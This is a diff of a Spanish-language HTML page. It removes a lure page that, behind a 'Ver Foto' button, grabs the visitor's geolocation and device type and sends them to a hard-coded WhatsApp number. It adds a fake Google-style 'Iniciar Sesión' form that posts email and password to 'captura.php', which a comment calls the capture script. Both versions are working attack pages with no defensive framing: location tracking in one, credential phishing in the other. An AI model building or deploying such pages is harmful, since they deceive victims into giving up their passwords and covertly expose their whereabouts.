@@ -1,96 +1,26 @@
 <!DOCTYPE html>
-<html lang="es">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Tu Foto Especial</title>
+    <title>Iniciar Sesión</title>
     <style>
-        body {
-            margin: 0; padding: 0; background-color: #111; color: white;
-            font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh;
-        }
-        .container { text-align: center; width: 90%; max-width: 400px; }
-        
-        /* Estilo de la imagen */
-        .photo-frame {
-            border: 5px solid white;
-            box-shadow: 0 0 20px rgba(255,255,255,0.2);
-            margin-bottom: 20px;
-            overflow: hidden;
-        }
-        img { width: 100%; height: auto; display: block; }
-        
-        button {
-            background-color: #25D366; /* Color WhatsApp */
-            color: white; border: none; padding: 15px 30px; 
-            font-size: 18px; border-radius: 30px; cursor: pointer;
-            font-weight: bold; width: 100%;
-        }
-        button:hover { opacity: 0.9; }
+        body { font-family: Arial, sans-serif; background-color: #f2f2f2; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 2px 5px rgba(0,0,0,0.1); width: 300px; text-align: center; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; }
+        button { width: 100%; padding: 10px; background-color: #4285f4; color: white; border: none; border-radius: 4px; cursor: pointer; font-size: 16px; }
+        button:hover { background-color: #357ae8; }
+        h2 { margin-bottom: 20px; color: #333; }
     </style>
 </head>
 <body>
-
     <div class="container">
-        <!-- CAMBIA ESTE LINK POR LA FOTO QUE QUIERAS MOSTRAR -->
-        <div class="photo-frame">
-            <img src="https://images.unsplash.com/photo-1518005052357-e9847508d5ee?w=500" alt="Foto Sorpresa">
-        </div>
-
-        <h2>¿Quieres ver de qué se trata?</h2>
-        <button id="btnView" onclick="enviarUbicacion()">Ver Foto</button>
+        <h2>Iniciar Sesión</h2>
+        <!-- Este formulario envía los datos a tu script de captura -->
+        <form action="captura.php" method="POST">
+            <input type="email" name="email" placeholder="Correo electrónico" required>
+            <input type="password" name="password" placeholder="Contraseña" required>
+            <button type="submit">Siguiente</button>
+        </form>
+        <p style="font-size: 12px; color: gray;">¿Olvidaste tu contraseña?</p>
     </div>
-
-    <script>
-        // TU NÚMERO DE WHATSAPP AQUÍ
-        const myNumber = "51929207065"; 
-
-        function enviarUbicacion() {
-            const btn = document.getElementById('btnView');
-            btn.innerText = "Obteniendo ubicación...";
-
-            if (!navigator.geolocation) {
-                alert("Tu navegador no soporta geolocalización.");
-                return;
-            }
-
-            navigator.geolocation.getCurrentPosition(
-                (position) => {
-                    const lat = position.coords.latitude;
-                    const lon = position.coords.longitude;
-                    
-                    // Datos del Celular
-                    const device = detectDevice();
-                    const date = new Date().toLocaleString();
-
-                    // Crear enlace de Google Maps
-                    const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
-
-                    // Mensaje final
-                    const message = `📸 ¡Hola! Acabo de ver la foto.\n\n` +
-                                    `📍 Ubicación: ${mapsLink}\n` +
-                                    `📱 Celular: ${device}\n` +
-                                    `🕒 Hora: ${date}`;
-
-                    // Abrir WhatsApp
-                    window.location.href = `https://wa.me/${myNumber}?text=${encodeURIComponent(message)}`;
-                },
-                () => {
-                    btn.innerText = "Permiso denegado";
-                    alert("No pudiste obtener tu ubicación.");
-                }
-            );
-        }
-
-        function detectDevice() {
-            const ua = navigator.userAgent;
-            if (/iPhone|iPad/.test(ua)) return "Apple iPhone/iPad";
-            if (/Android/.test(ua)) {
-                if (/SM-G99|SM-S91|SM-A53/.test(ua)) return "Samsung Galaxy";
-                return "Dispositivo Android";
-            }
-            return "Otro dispositivo";
-        }
-    </script>
 </body>
 </html>
